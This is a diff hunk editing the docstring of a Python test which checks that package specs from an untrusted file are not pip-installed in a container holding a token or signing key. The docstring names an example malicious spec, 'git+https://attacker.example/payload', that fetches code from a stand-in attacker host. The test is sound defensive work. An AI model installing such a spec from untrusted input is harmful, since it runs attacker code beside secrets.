@@ -192,7 +192,7 @@ def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
     """``cluster_packages`` is pip-installed in the container that holds the token.
 
     A spec is code: ``git+https://attacker.example/payload`` runs its build
-    in the job, where ``CLUSTRIX_HF_TOKEN`` is a secret. From an untrusted
+    in the job, which holds the payload and signing key. From an untrusted
     source it is ignored with a warning, as ``hf_image`` is; the local
     environment's mirror and ``@cluster``'s own per-call list are kept.
 
